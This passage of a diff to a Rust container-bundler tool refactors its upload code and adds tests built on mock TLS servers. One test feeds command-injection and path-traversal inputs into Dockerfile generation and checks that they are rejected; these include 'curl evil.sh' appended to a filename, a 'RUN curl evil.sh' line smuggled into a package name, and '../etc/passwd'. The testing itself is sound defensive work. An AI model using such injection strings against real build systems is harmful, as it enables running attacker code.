+                    stdout_str, stderr_str
+                );
+                let _ = fs::write(&log_path, combined);
 
-                print!( "{}", stdout_str );
-                eprint!( "{}", stderr_str );
+                print!("{}", stdout_str);
+                eprint!("{}", stderr_str);
 
-                if( !out.status.success() )
-                {
-                    return Err( "Error building container image".to_string() );
+                if !out.status.success() {
+                    return Err("Error building container image".to_string());
                 }
             }
-            Err( err ) => {
-                let _ = fs::write( &log_path, format!( "Failed to execute build command: {}", err ) );
-                return Err( format!( "Failed to execute build command: {}", err ) );
+            Err(err) => {
+                let _ = fs::write(
+                    &log_path,
+                    format!("Failed to execute build command: {}", err),
+                );
+                return Err(format!("Failed to execute build command: {}", err));
             }
         }
 
-        println!( "\x1b[32;1mSuccessfully bundled Aether pod container image!\x1b[0m" );
-        println!( "To run the pod using the daemon sandbox, register and execute via the state panel." );
+        println!("\x1b[32;1mSuccessfully bundled Aether pod container image!\x1b[0m");
+        println!(
+            "To run the pod using the daemon sandbox, register and execute via the state panel."
+        );
     }
 
-    if let Some( ref target_name ) = upload_target
-    {
-        let config = match( aether_config )
-        {
-            Some( c ) => c,
-            None => {
-                return Err( "No .aether configuration file located. Cannot upload.".to_string() );
-            }
-        };
-
-        let storage_map = match( config.storage )
-        {
-            Some( m ) => m,
-            None => {
-                return Err( "No 'storage' targets defined in .aether config file.".to_string() );
-            }
-        };
-
-        let target = match( storage_map.get( target_name ))
-        {
-            Some( t ) => t,
-            None => {
-                return Err( format!( "Storage target '{}' is not defined in .aether config file.", target_name ));
-            }
-        };
-
-        if( export_image )
-        {
-            if( build_tool.is_empty() )
-            {
-                return Err( "Cannot export image because neither podman nor docker is installed.".to_string() );
+    if let Some((target_name, target)) = resolved_upload_target {
+        if export_image {
+            if build_tool.is_empty() {
+                return Err(
+                    "Cannot export image because neither podman nor docker is installed."
+                        .to_string(),
+                );
             }
 
-            println!( "Exporting container image {} to tarball...", image );
-            let image_tar_path = instances_dir.join( "image.tar" );
+            println!("Exporting container image {} to tarball...", image);
+            let image_tar_path = instances_dir.join("image.tar");
 
-            let save_status = Command::new( &build_tool )
-                .arg( "save" )
-                .arg( "-o" )
-                .arg( &image_tar_path )
-                .arg( &image )
+            let save_status = Command::new(&build_tool)
+                .arg("save")
+                .arg("-o")
+                .arg(&image_tar_path)
+                .arg(&image)
                 .status();
 
-            if( save_status.map( |s| !s.success() ).unwrap_or( true ))
-            {
-                return Err( "Failed to export container image".to_string() );
+            if save_status.map(|s| !s.success()).unwrap_or(true) {
+                return Err("Failed to export container image".to_string());
             }
         }
 
-        let bundle_filename = format!( "{}-pod.tar.gz", instance_id );
-        let bundle_path = std::env::temp_dir().join( &bundle_filename );
+        let bundle_filename = format!("{}-pod.tar.gz", instance_id);
+        let bundle_path = std::env::temp_dir().join(format!(
+            ".aether-upload-{}-{}",
+            std::process::id(),
+            bundle_filename
+        ));
 
-        let mut instances_dir_parent = instances_dir.clone();
-        instances_dir_parent.pop();
+        println!("Creating bundle archive: {}...", bundle_filename);
+        let archive_res = create_pod_bundle_tar_gz(&instance_id, &instances_dir, &bundle_path);
 
-        println!( "Creating bundle archive: {}...", bundle_filename );
-
-        let tar_status = Command::new( "tar" )
-            .arg( "-czf" )
-            .arg( &bundle_path )
-            .arg( "-C" )
-            .arg( &instances_dir_parent )
-            .arg( &instance_id )
-            .status();
-
-        if( export_image )
-        {
-            let _ = fs::remove_file( instances_dir.join( "image.tar" ));
+        if export_image {
+            let _ = fs::remove_file(instances_dir.join("image.tar"));
         }
 
-        if( tar_status.map( |s| !s.success() ).unwrap_or( true ))
-        {
-            return Err( "Failed to compile pod bundle archive".to_string() );
-        }
+        archive_res?;
 
-        match( target )
-        {
-            StorageTarget::Http( http ) => {
-                println!( "Uploading bundle via HTTP to {}...", http.url );
-                let method = http.method.clone().unwrap_or_else( || "PUT".to_string() );
-
-                let mut curl_cmd = Command::new( "curl" );
-                curl_cmd
-                    .arg( "-X" )
-                    .arg( &method )
-                    .arg( "-T" )
-                    .arg( &bundle_path );
-
-                if let Some( ref headers ) = http.headers
-                {
-                    for ( k, v ) in headers
-                    {
-                        curl_cmd.arg( "-H" ).arg( format!( "{}: {}", k, v ));
-                    }
-                }
-
-                curl_cmd.arg( &http.url );
-
-                let status = curl_cmd.status();
-
-                if( status.map( |s| !s.success() ).unwrap_or( true ))
-                {
-                    let _ = fs::remove_file( &bundle_path );
-
-                    return Err( "HTTP upload failed".to_string() );
-                }
+        let upload_res = match target {
+            StorageTarget::Http(ref http) => {
+                println!("Uploading bundle via HTTP to {}...", http.url);
+                upload_bundle_http(http, &bundle_path, tls_cfg)
             }
-            StorageTarget::Sftp( sftp ) => {
-                let port = sftp.port.unwrap_or( 22 );
-                let path = sftp.path.as_deref().unwrap_or( "" ).trim_start_matches( '/' );
-                let dest_url = format!( "sftp://{}:{}/{}/{}", sftp.host, port, path, bundle_filename );
-                println!( "Uploading bundle via SFTP to {}...", dest_url );
-
-                let mut curl_cmd = Command::new( "curl" );
-                curl_cmd
-                    .arg( "-T" )
-                    .arg( &bundle_path )
-                    .arg( &dest_url );
-
-                if let Some( ref password ) = sftp.password
-                {
-                    curl_cmd.arg( "-u" ).arg( format!( "{}:{}", sftp.username, password ));
-                }
-                else
-                {
-                    curl_cmd.arg( "-u" ).arg( &sftp.username );
-                }
-
-                let status = curl_cmd.status();
-
-                if( status.map( |s| !s.success() ).unwrap_or( true ))
-                {
-                    let _ = fs::remove_file( &bundle_path );
-
-                    return Err( "SFTP upload failed".to_string() );
-                }
+            StorageTarget::S3(ref s3) => {
+                println!("Uploading bundle via S3 to bucket: {}...", s3.bucket);
+                upload_bundle_s3(s3, &bundle_filename, &bundle_path, tls_cfg)
             }
-            StorageTarget::S3( s3 ) => {
-                println!( "Uploading bundle via S3 to bucket: {}...", s3.bucket );
+            StorageTarget::Sftp(_) => Err(sftp_retirement_error(&target_name)),
+        };
 
-                let client = S3Client::new(
-                    &s3.endpoint,
-                    &s3.bucket,
-                    &s3.region,
-                    &s3.access_key_id,
-                    &s3.secret_access_key,
-                );
+        let _ = fs::remove_file(&bundle_path);
+        upload_res?;
 
-                let url = match( client.presign_put_url( &bundle_filename, std::time::Duration::from_secs( 3600 ) ) )
-                {
-                    Ok( u ) => u,
-                    Err( err ) => {
-                        let _ = fs::remove_file( &bundle_path );
-
-                        return Err( format!( "Failed to generate S3 presigned URL: {}", err ) );
-                    }
-                };
-
-                let mut curl_cmd = Command::new( "curl" );
-                curl_cmd
-                    .arg( "-X" )
-                    .arg( "PUT" )
-                    .arg( "-T" )
-                    .arg( &bundle_path )
-                    .arg( &url );
-
-                let status = curl_cmd.status();
-
-                if( status.map( |s| !s.success() ).unwrap_or( true ))
-                {
-                    let _ = fs::remove_file( &bundle_path );
-
-                    return Err( "S3 upload failed via curl".to_string() );
-                }
-            }
-        }
-
-        let _ = fs::remove_file( &bundle_path );
-        println!( "\x1b[32;1mBundle upload completed successfully!\x1b[0m" );
+        println!("\x1b[32;1mBundle upload completed successfully!\x1b[0m");
     }
 
-    Ok( () )
+    Ok(())
 }
 
-fn main()
-{
+fn main() {
     let args: Vec<String> = env::args().collect();
 
-    if( args.iter().any( |a| a == "-v" || a == "--version" || a == "version" ))
+    if args
+        .iter()
+        .any(|a| a == "-v" || a == "--version" || a == "version")
     {
         println!("aether-bundler {}", env!("CARGO_PKG_VERSION"));
-
         return;
     }
 
-    if( args.iter().any( |a| a == "-h" || a == "--help" ) || args.get( 1 ).map( |s| s.as_str() ) == Some( "help" ))
+    if args.iter().any(|a| a == "-h" || a == "--help")
+        || args.get(1).map(|s| s.as_str()) == Some("help")
     {
         let app = build_cli_app();
-        if let Some( cmd ) = args.get( 2 ).filter( |_| args.get( 1 ).map( |s| s.as_str() ) == Some( "help" ) )
-            && let Some( sub_help ) = app.render_subcommand_help( cmd )
+        if let Some(cmd) = args
+            .get(2)
+            .filter(|_| args.get(1).map(|s| s.as_str()) == Some("help"))
+            && let Some(sub_help) = app.render_subcommand_help(cmd)
         {
-            print!( "{}", sub_help );
+            print!("{}", sub_help);
             return;
         }
         show_help();
-
         return;
     }
 
-    if args.get( 1 ).map( |s| s.as_str() ) == Some( "completions" )
-    {
+    if args.get(1).map(|s| s.as_str()) == Some("completions") {
         let app = build_cli_app();
-        let parsed = app.parse_args( args.iter().skip( 1 ) );
-        if let Err( e ) = app.try_handle_standard_command( &parsed )
-        {
-            eprintln!( "Error: {}", e );
-            std::process::exit( 1 );
+        let parsed = app.parse_args(args.iter().skip(1));
+        if let Err(e) = app.try_handle_standard_command(&parsed) {
+            eprintln!("Error: {}", e);
+            std::process::exit(1);
         }
         return;
     }
 
-    let keep_tmp = args.iter().any( |a| a == "--keep-tmp" );
+    let keep_tmp = args.iter().any(|a| a == "--keep-tmp");
     let mut temp_dir_to_clean = None;
 
-    let result = run_bundler( &args, &mut temp_dir_to_clean );
+    let result = run_bundler(&args, &mut temp_dir_to_clean);
 
-    if let Err( err ) = result
-    {
-        eprintln!( "\x1b[31mBundler Error: {}\x1b[0m", err );
+    if let Err(err) = result {
+        eprintln!("\x1b[31mBundler Error: {}\x1b[0m", err);
 
-        if( !keep_tmp )
-        {
-            if let Some( ref path ) = temp_dir_to_clean
-            {
-                println!( "Cleaning up temporary build folder: {}...", path.display() );
-                let _ = fs::remove_dir_all( path );
+        if !keep_tmp {
+            if let Some(ref path) = temp_dir_to_clean {
+                println!("Cleaning up temporary build folder: {}...", path.display());
+                let _ = fs::remove_dir_all(path);
             }
-        }
-        else if( temp_dir_to_clean.is_some() )
-        {
-            println!( "\x1b[33mWarning: Kept temporary build folder: {}\x1b[0m", temp_dir_to_clean.as_ref().unwrap().display() );
+        } else if let Some(ref path) = temp_dir_to_clean {
+            println!(
+                "\x1b[33mWarning: Kept temporary build folder: {}\x1b[0m",
+                path.display()
+            );
         }
 
-        std::process::exit( 1 );
+        std::process::exit(1);
     }
 
-    if( !keep_tmp )
-        && let Some( ref path ) = temp_dir_to_clean
-        {
-            println!( "Cleaning up temporary build folder: {}...", path.display() );
-            let _ = fs::remove_dir_all( path );
-        }
+    if !keep_tmp && let Some(ref path) = temp_dir_to_clean {
+        println!("Cleaning up temporary build folder: {}...", path.display());
+        let _ = fs::remove_dir_all(path);
+    }
 }
 
-fn validate_dockerfile_relative_path( value: &str, field: &str ) -> Result<(), String>
-{
+fn validate_dockerfile_relative_path(value: &str, field: &str) -> Result<(), String> {
     if value.is_empty()
-        || value.starts_with( '/' )
-        || value.starts_with( '-' )
-        || value.contains( ".." )
-        || value.chars().any( |c| {
-            !( c.is_ascii_alphanumeric() || c == '_' || c == '.' || c == '/' || c == '-' )
-        } )
+        || value.starts_with('/')
+        || value.starts_with('-')
+        || value.contains("..")
+        || value
+            .chars()
+            .any(|c| !(c.is_ascii_alphanumeric() || c == '_' || c == '.' || c == '/' || c == '-'))
     {
-        return Err( format!( "Invalid {} for Dockerfile generation: '{}'", field, value ) );
+        return Err(format!(
+            "Invalid {} for Dockerfile generation: '{}'",
+            field, value
+        ));
     }
-    Ok( () )
+    Ok(())
 }
 
-fn sanitize_dockerfile_env_value( value: &str, field: &str ) -> Result<String, String>
-{
-    if value.chars().any( |c| c.is_control() )
-    {
-        return Err( format!( "Invalid control character in {} for Dockerfile generation", field ) );
+fn sanitize_dockerfile_env_value(value: &str, field: &str) -> Result<String, String> {
+    if value.chars().any(|c| c.is_control()) {
+        return Err(format!(
+            "Invalid control character in {} for Dockerfile generation",
+            field
+        ));
     }
-    Ok( value.replace( '\\', "\\\\" ).replace( '"', "\\\"" ).replace( '$', "\\$" ) )
+    Ok(value
+        .replace('\\', "\\\\")
+        .replace('"', "\\\"")
+        .replace('$', "\\$"))
 }
 
 fn build_dockerfile_and_default_command(
@@ -1505,12 +1524,11 @@ fn build_dockerfile_and_default_command(
     build_dir: &str,
     has_build_script: bool,
     is_bun: bool,
-) -> Result<(Vec<String>, String), String>
-{
-    let escaped_name = sanitize_dockerfile_env_value( pkg_name, "package name" )?;
-    let escaped_version = sanitize_dockerfile_env_value( pkg_version, "package version" )?;
-    validate_dockerfile_relative_path( main_file, "main file" )?;
-    validate_dockerfile_relative_path( build_dir, "webBuildDir" )?;
+) -> Result<(Vec<String>, String), String> {
+    let escaped_name = sanitize_dockerfile_env_value(pkg_name, "package name")?;
+    let escaped_version = sanitize_dockerfile_env_value(pkg_version, "package version")?;
+    validate_dockerfile_relative_path(main_file, "main file")?;
+    validate_dockerfile_relative_path(build_dir, "webBuildDir")?;
 
     let env_instructions = format!(
         "ENV npm_package_name=\"{}\"\n\
@@ -1521,8 +1539,7 @@ fn build_dockerfile_and_default_command(
     let default_command;
     let dockerfile_content;
 
-    if runtime_str == "web" || runtime_str == "static"
-    {
+    if runtime_str == "web" || runtime_str == "static" {
         default_command = vec![
             "busybox".to_string(),
             "httpd".to_string(),
@@ -1533,10 +1550,8 @@ fn build_dockerfile_and_default_command(
             "/app".to_string(),
         ];
 
-        if has_build_script
-        {
-            if is_bun
-            {
+        if has_build_script {
+            if is_bun {
                 dockerfile_content = format!(
                     "FROM oven/bun:alpine AS builder\n\
                     WORKDIR /app\n\
@@ -1548,9 +1563,7 @@ fn build_dockerfile_and_default_command(
                     COPY --from=builder /app/{} /static\n",
                     build_dir
                 );
-            }
-            else
-            {
+            } else {
                 dockerfile_content = format!(
                     "FROM node:alpine AS builder\n\
                     WORKDIR /app\n\
@@ -1563,16 +1576,12 @@ fn build_dockerfile_and_default_command(
                     build_dir
                 );
             }
-        }
-        else
-        {
+        } else {
             dockerfile_content = "FROM flashspys/nginx-static\nCOPY . /static\n".to_string();
         }
-    }
-    else if runtime_str == "bun"
-    {
-        default_command = vec![ "bun".to_string(), "run".to_string(), main_file.to_string() ];
-        let cmd_json = webergency_stack_core::codec::json::to_string( &default_command );
+    } else if runtime_str == "bun" {
+        default_command = vec!["bun".to_string(), "run".to_string(), main_file.to_string()];
+        let cmd_json = webergency_stack_core::codec::json::to_string(&default_command);
         dockerfile_content = format!(
             "FROM oven/bun:alpine\n\
             WORKDIR /app\n\
@@ -1582,16 +1591,14 @@ fn build_dockerfile_and_default_command(
             CMD {}\n",
             env_instructions, cmd_json
         );
-    }
-    else if runtime_str == "deno"
-    {
+    } else if runtime_str == "deno" {
         default_command = vec![
             "deno".to_string(),
             "run".to_string(),
             "--allow-net".to_string(),
             main_file.to_string(),
         ];
-        let cmd_json = webergency_stack_core::codec::json::to_string( &default_command );
+        let cmd_json = webergency_stack_core::codec::json::to_string(&default_command);
         dockerfile_content = format!(
             "FROM denoland/deno:alpine\n\
             WORKDIR /app\n\
@@ -1600,10 +1607,8 @@ fn build_dockerfile_and_default_command(
             CMD {}\n",
             env_instructions, main_file, cmd_json
         );
-    }
-    else
-    {
-        default_command = vec![ "node".to_string(), ".".to_string() ];
+    } else {
+        default_command = vec!["node".to_string(), ".".to_string()];
         dockerfile_content = format!(
             "FROM node:alpine\n\
             WORKDIR /app\n\
@@ -1615,44 +1620,166 @@ fn build_dockerfile_and_default_command(
         );
     }
 
-    Ok( ( default_command, dockerfile_content ) )
+    Ok((default_command, dockerfile_content))
 }
 
 #[cfg(test)]
 mod tests {
     use super::*;
+    use std::io::{BufRead, BufReader, Read, Write};
+    use std::net::TcpListener;
+    use std::sync::{Arc, Mutex};
+    use std::thread;
+    use webergency_stack_core::net::tls::{TlsServerConfig, TlsStream};
+    use webergency_stack_core::security::crypto::base64::encode as encode_base64;
+    use webergency_stack_core::security::crypto::ed25519::Keypair as Ed25519Keypair;
+    use webergency_stack_core::security::crypto::sha512::Sha512;
+    use webergency_stack_core::security::crypto::x509::{
+        RootCertStore, generate_self_signed_ed25519_cert,
+    };
+    use webergency_stack_core::storage::archive::ZipWriter;
+
+    static ENV_LOCK: Mutex<()> = Mutex::new(());
+
+    struct EmptyPathGuard {
+        prev_path: Option<std::ffi::OsString>,
+    }
+
+    impl EmptyPathGuard {
+        fn enter() -> Self {
+            let prev_path = env::var_os("PATH");
+            // SAFETY: serialized via ENV_LOCK in unit tests.
+            unsafe {
+                env::set_var("PATH", "");
+            }
+            Self { prev_path }
+        }
+    }
+
+    impl Drop for EmptyPathGuard {
+        fn drop(&mut self) {
+            // SAFETY: serialized via ENV_LOCK in unit tests.
+            unsafe {
+                match self.prev_path.take() {
+                    Some(val) => env::set_var("PATH", val),
+                    None => env::remove_var("PATH"),
+                }
+            }
+        }
+    }
+
+    fn read_http_request_with_body<R: Read>(
+        stream: &mut R,
+    ) -> (String, Vec<(String, String)>, Vec<u8>) {
+        let mut reader = BufReader::new(stream);
+        let mut req_line = String::new();
+        reader.read_line(&mut req_line).unwrap();
+        let mut headers = Vec::new();
+        let mut content_length = 0usize;
+        loop {
+            let mut line = String::new();
+            let n = reader.read_line(&mut line).unwrap();
+            if n == 0 || line == "\r\n" || line == "\n" {
+                break;
+            }
+            if let Some((k, v)) = line.split_once(':') {
+                let key = k.trim().to_ascii_lowercase();
+                let val = v.trim().to_string();
+                if key == "content-length" {
+                    content_length = val.parse().unwrap_or(0);
+                }
+                headers.push((key, val));
+            }
+        }
+        let mut body = vec![0u8; content_length];
+        if content_length > 0 {
+            reader.read_exact(&mut body).unwrap();
+        }
+        (req_line.trim().to_string(), headers, body)
+    }
+
+    fn build_tgz_archive(prefix: &str, entries: &[(&str, &[u8], u32)]) -> Vec<u8> {
+        let mut out = Vec::new();
+        {
+            let gz = GzipEncoder::new(&mut out).unwrap();
+            let mut tar = TarStreamWriter::new(gz);
+            if !prefix.is_empty() {
+                tar.append_dir(prefix, 0o755).unwrap();
+            }
+            for (rel, data, mode) in entries {
+                let full = if prefix.is_empty() {
+                    (*rel).to_string()
+                } else {
+                    format!("{}/{}", prefix, rel)
+                };
+                tar.append_file(&full, data, *mode).unwrap();
+            }
+            let gz = tar.finish().unwrap();
+            gz.finish().unwrap();
+        }
+        out
+    }
+
+    fn build_zip_archive(prefix: &str, entries: &[(&str, &[u8], u32)]) -> Vec<u8> {
+        let mut cursor = std::io::Cursor::new(Vec::new());
+        {
+            let mut zw = ZipWriter::new(&mut cursor);
+            if !prefix.is_empty() {
+                zw.add_dir(prefix, 0o755).unwrap();
+            }
+            for (rel, data, mode) in entries {
+                let full = if prefix.is_empty() {
+                    (*rel).to_string()
+                } else {
+                    format!("{}/{}", prefix, rel)
+                };
+                zw.add_file(&full, data, *mode).unwrap();
+            }
+            zw.finish().unwrap();
+        }
+        cursor.into_inner()
+    }
 
     #[test]
     fn test_dockerfile_generation_rejects_injection_and_escapes_env() {
-        assert!(build_dockerfile_and_default_command(
-            "deno",
-            "app",
-            "1.0.0",
-            "index.ts && curl evil.sh",
-            "dist",
-            false,
-            false,
-        ).is_err());
+        assert!(
+            build_dockerfile_and_default_command(
+                "deno",
+                "app",
+                "1.0.0",
+                "index.ts && curl evil.sh",
+                "dist",
+                false,
+                false,
+            )
+            .is_err()
+        );
 
-        assert!(build_dockerfile_and_default_command(
-            "web",
-            "app",
-            "1.0.0",
-            "index.js",
-            "../etc/passwd",
-            true,
-            false,
-        ).is_err());
+        assert!(
+            build_dockerfile_and_default_command(
+                "web",
+                "app",
+                "1.0.0",
+                "index.js",
+                "../etc/passwd",
+                true,
+                false,
+            )
+            .is_err()
+        );
 
-        assert!(build_dockerfile_and_default_command(
-            "node",
-            "app\"\nRUN curl evil.sh",
-            "1.0.0",
-            "index.js",
-            "dist",
-            false,
-            false,
-        ).is_err());
+        assert!(
+            build_dockerfile_and_default_command(
+                "node",
+                "app\"\nRUN curl evil.sh",
+                "1.0.0",
+                "index.js",
+                "dist",
+                false,
+                false,
+            )
+            .is_err()
+        );
 
         let (cmd, dockerfile) = build_dockerfile_and_default_command(
             "bun",
@@ -1662,7 +1789,8 @@ mod tests {
             "dist",
             false,
             true,
-        ).unwrap();
+        )
+        .unwrap();
         assert_eq!(cmd, vec!["bun", "run", "src/index.ts"]);
         assert!(dockerfile.contains("CMD [\"bun\",\"run\",\"src/index.ts\"]"));
     }
@@ -1693,7 +1821,10 @@ ports:
         let ips = cfg.allowed_ips.clone().or(cfg.ips.clone()).unwrap();
         assert_eq!(ips, vec!["8.8.8.8".to_string()]);
         let ports = cfg.ports.unwrap();
-        assert_eq!(ports.get("8080").map(|s| s.as_str()), Some("api.example.com"));
+        assert_eq!(
+            ports.get("8080").map(|s| s.as_str()),
+            Some("api.example.com")
+        );
         assert_eq!(ports.get("443").map(|s| s.as_str()), Some("8443"));
     }
 
@@ -1713,41 +1844,568 @@ container:
 
     #[test]
     fn test_json_value_as_string_ports() {
-        assert_eq!(json_value_as_string(&webergency_stack_core::json!(8080)), Some("8080".to_string()));
-        assert_eq!(json_value_as_string(&webergency_stack_core::json!("8080")), Some("8080".to_string()));
+        assert_eq!(
+            json_value_as_string(&webergency_stack_core::json!(8080)),
+            Some("8080".to_string())
+        );
+        assert_eq!(
+            json_value_as_string(&webergency_stack_core::json!("8080")),
+            Some("8080".to_string())
+        );
     }
 
     #[test]
-    fn test_resolve_dockerfile_prefers_aether_docker()
-    {
-        let dir = std::env::temp_dir().join( format!(
-            "aether-docker-resolve-{}",
-            std::process::id()
-        ));
-        let _ = fs::remove_dir_all( &dir );
-        fs::create_dir_all( &dir ).unwrap();
-        fs::write( dir.join( "Dockerfile" ), "FROM node:alpine\n" ).unwrap();
-        fs::write( dir.join( "aether.docker" ), "FROM python:3.12-slim\n" ).unwrap();
+    fn test_resolve_dockerfile_prefers_aether_docker() {
+        let dir =
+            std::env::temp_dir().join(format!("aether-docker-resolve-{}", std::process::id()));
+        let _ = fs::remove_dir_all(&dir);
+        fs::create_dir_all(&dir).unwrap();
+        fs::write(dir.join("Dockerfile"), "FROM node:alpine\n").unwrap();
+        fs::write(dir.join("aether.docker"), "FROM python:3.12-slim\n").unwrap();
 
-        let resolved = resolve_dockerfile_path( &dir );
-        assert_eq!( resolved.file_name().and_then( |n| n.to_str() ), Some( "aether.docker" ));
+        let resolved = resolve_dockerfile_path(&dir);
+        assert_eq!(
+            resolved.file_name().and_then(|n| n.to_str()),
+            Some("aether.docker")
+        );
 
-        let _ = fs::remove_dir_all( &dir );
+        let _ = fs::remove_dir_all(&dir);
     }
 
     #[test]
-    fn test_resolve_dockerfile_falls_back_to_dockerfile()
-    {
-        let dir = std::env::temp_dir().join( format!(
-            "aether-docker-fallback-{}",
-            std::process::id()
-        ));
-        let _ = fs::remove_dir_all( &dir );
-        fs::create_dir_all( &dir ).unwrap();
+    fn test_resolve_dockerfile_falls_back_to_dockerfile() {
+        let dir =
+            std::env::temp_dir().join(format!("aether-docker-fallback-{}", std::process::id()));
+        let _ = fs::remove_dir_all(&dir);
+        fs::create_dir_all(&dir).unwrap();
 
-        let resolved = resolve_dockerfile_path( &dir );
-        assert_eq!( resolved.file_name().and_then( |n| n.to_str() ), Some( "Dockerfile" ));
+        let resolved = resolve_dockerfile_path(&dir);
+        assert_eq!(
+            resolved.file_name().and_then(|n| n.to_str()),
+            Some("Dockerfile")
+        );
 
-        let _ = fs::remove_dir_all( &dir );
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn test_e2e_pure_rust_bundler_npm_zip_tgz_s3_https_and_sftp_retirement_with_empty_path() {
+        let _env_guard = ENV_LOCK.lock().unwrap_or_else(|p| p.into_inner());
+        let _empty_path = EmptyPathGuard::enter();
+
+        let kp = Ed25519Keypair::from_seed(&[0x93u8; 32]);
+        let (cert_der, _) =
+            generate_self_signed_ed25519_cert("localhost", &["localhost", "127.0.0.1"], &kp);
+        let srv_tls = Arc::new(TlsServerConfig::new(vec![cert_der.clone()], kp));
+
+        let mut roots = RootCertStore::new();
+        roots.add_der(&cert_der).unwrap();
+        let client_tls = TlsClientConfig::with_root_store(roots);
+
+        let test_root =
+            std::env::temp_dir().join(format!("aether_bundler_e2e_{}", std::process::id()));
+        let _ = fs::remove_dir_all(&test_root);
+        let instances_root = test_root.join("instances");
+        fs::create_dir_all(&instances_root).unwrap();
+
+        // --- Part 1: Scoped npm @scope/pkg@^1.2.0 -> Cross-origin HTTPS CDN -> S3 HTTPS Upload ---
+        let npm_tgz = build_tgz_archive(
+            "package",
+            &[
+                (
+                    "package.json",
+                    br#"{"name":"@scope/pkg","version":"1.2.5","main":"index.js"}"#,
+                    0o644,
+                ),
+                ("index.js", b"console.log('hello');\n", 0o644),
+                ("bin/boot.sh", b"#!/bin/sh\necho boot\n", 0o755),
+            ],
+        );
+        let npm_integrity = format!("sha512-{}", encode_base64(&Sha512::digest(&npm_tgz)));
+
+        let cdn_listener = TcpListener::bind("127.0.0.1:0").unwrap();
+        let cdn_port = cdn_listener.local_addr().unwrap().port();
+        let cdn_auth_leaked = Arc::new(Mutex::new(false));
+        let cdn_auth_clone = Arc::clone(&cdn_auth_leaked);
+        let cdn_tls = Arc::clone(&srv_tls);
+        let npm_tgz_clone = npm_tgz.clone();
+
+        let cdn_thread = thread::spawn(move || {
+            let (tcp, _) = cdn_listener.accept().unwrap();
+            let mut tls = TlsStream::accept(tcp, &cdn_tls).unwrap();
+            let (_req, hdrs, _) = read_http_request_with_body(&mut tls);
+            if hdrs.iter().any(|(k, _)| k == "authorization") {
+                *cdn_auth_clone.lock().unwrap() = true;
+            }
+            let head = format!(
+                "HTTP/1.1 200 OK\r\nContent-Type: application/gzip\r\nContent-Length: {}\r\nConnection: close\r\n\r\n",
+                npm_tgz_clone.len()
+            );
+            tls.write_all(head.as_bytes()).unwrap();
+            tls.write_all(&npm_tgz_clone).unwrap();
+            tls.flush().unwrap();
+        });
+
+        let reg_listener = TcpListener::bind("127.0.0.1:0").unwrap();
+        let reg_port = reg_listener.local_addr().unwrap().port();
+        let reg_tls = Arc::clone(&srv_tls);
+        let packument_str =
+            webergency_stack_core::codec::json::to_string(&webergency_stack_core::json!({
+                "name": "@scope/pkg",
+                "dist-tags": { "latest": "1.2.5" },
+                "versions": {
+                    "1.1.0": {
+                        "version": "1.1.0",
+                        "dist": {
+                            "tarball": format!("https://localhost:{}/tgz/pkg-1.1.0.tgz", reg_port),
+                            "integrity": npm_integrity
+                        }
+                    },
+                    "1.2.5": {
+                        "version": "1.2.5",
+                        "dist": {
+                            "tarball": format!("https://localhost:{}/tgz/pkg-1.2.5.tgz", reg_port),
+                            "integrity": npm_integrity
+                        }
+                    },
+                    "2.0.0": {
+                        "version": "2.0.0",
+                        "dist": {
+                            "tarball": format!("https://localhost:{}/tgz/pkg-2.0.0.tgz", reg_port),
+                            "integrity": npm_integrity
+                        }
+                    }
+                }
+            }));
+
+        let reg_thread = thread::spawn(move || {
+            for _ in 0..2 {
+                let (tcp, _) = reg_listener.accept().unwrap();
+                let mut tls = TlsStream::accept(tcp, &reg_tls).unwrap();
+                let (req_line, hdrs, _) = read_http_request_with_body(&mut tls);
+                assert_eq!(
+                    hdrs.iter()
+                        .find(|(k, _)| k == "authorization")
+                        .map(|(_, v)| v.as_str()),
+                    Some("Bearer npm-secret-tok")
+                );
+                if req_line.contains("/@scope%2Fpkg ") {
+                    let resp = format!(
+                        "HTTP/1.1 200 OK\r\nContent-Type: application/json\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{}",
+                        packument_str.len(),
+                        packument_str
+                    );
+                    tls.write_all(resp.as_bytes()).unwrap();
+                } else {
+                    let loc = format!("https://127.0.0.1:{}/cdn/pkg-1.2.5.tgz", cdn_port);
+                    let resp = format!(
+                        "HTTP/1.1 302 Found\r\nLocation: {}\r\nContent-Length: 0\r\nConnection: close\r\n\r\n",
+                        loc
+                    );
+                    tls.write_all(resp.as_bytes()).unwrap();
+                }
+                tls.flush().unwrap();
+            }
+        });
+
+        let s3_listener = TcpListener::bind("127.0.0.1:0").unwrap();
+        let s3_port = s3_listener.local_addr().unwrap().port();
+        let s3_tls = Arc::clone(&srv_tls);
+        let s3_uploaded_req = Arc::new(Mutex::new((String::new(), Vec::<u8>::new())));
+        let s3_uploaded_clone = Arc::clone(&s3_uploaded_req);
+
+        let s3_thread = thread::spawn(move || {
+            let (tcp, _) = s3_listener.accept().unwrap();
+            let mut tls = TlsStream::accept(tcp, &s3_tls).unwrap();
+            let (req_line, _hdrs, body) = read_http_request_with_body(&mut tls);
+            *s3_uploaded_clone.lock().unwrap() = (req_line, body);
+            tls.write_all(
+                b"HTTP/1.1 200 OK\r\nETag: \"mock-etag\"\r\nContent-Length: 0\r\nConnection: close\r\n\r\n",
+            )
+            .unwrap();
+            tls.flush().unwrap();
+        });
+
+        let mut cfg = AetherConfig::default();
+        cfg.npm.scoped_registries.insert(
+            "@scope".to_string(),
+            format!("https://localhost:{}", reg_port),
+        );
+        cfg.npm
+            .scoped_tokens
+            .insert("@scope".to_string(), "npm-secret-tok".to_string());
+        cfg.storage.insert(
+            "mock-s3".to_string(),
+            StorageTarget::S3(S3StorageConfig {
+                endpoint: format!("https://127.0.0.1:{}", s3_port),
+                bucket: "pod-bundles".to_string(),
+                region: "us-east-1".to_string(),
+                access_key_id: "AKIA_TEST".to_string(),
+                secret_access_key: "SECRET_TEST".to_string(),
+                path_style: true,
+            }),
+        );
+        cfg.storage.insert(
+            "retired-sftp".to_string(),
+            StorageTarget::Sftp(aether_common::system::SftpStorageConfig {
+                host: Some("legacy.example.com".to_string()),
+                ..Default::default()
+            }),
+        );
+
+        let rt_opts = BundlerRuntimeOptions {
+            config_override: Some(cfg.clone()),
+            tls_config: Some(client_tls.clone()),
+            use_env_npm_token: false,
+        };
+
+        let mut temp_clean = None;
+        let args = vec![
+            "aether-bundler".to_string(),
+            "@scope/pkg@^1.2.0".to_string(),
+            "--name".to_string(),
+            "scoped-svc".to_string(),
+            "--id".to_string(),
+            "inst-npm-1".to_string(),
+            "--instances-path".to_string(),
+            instances_root.to_str().unwrap().to_string(),
+            "--no-build".to_string(),
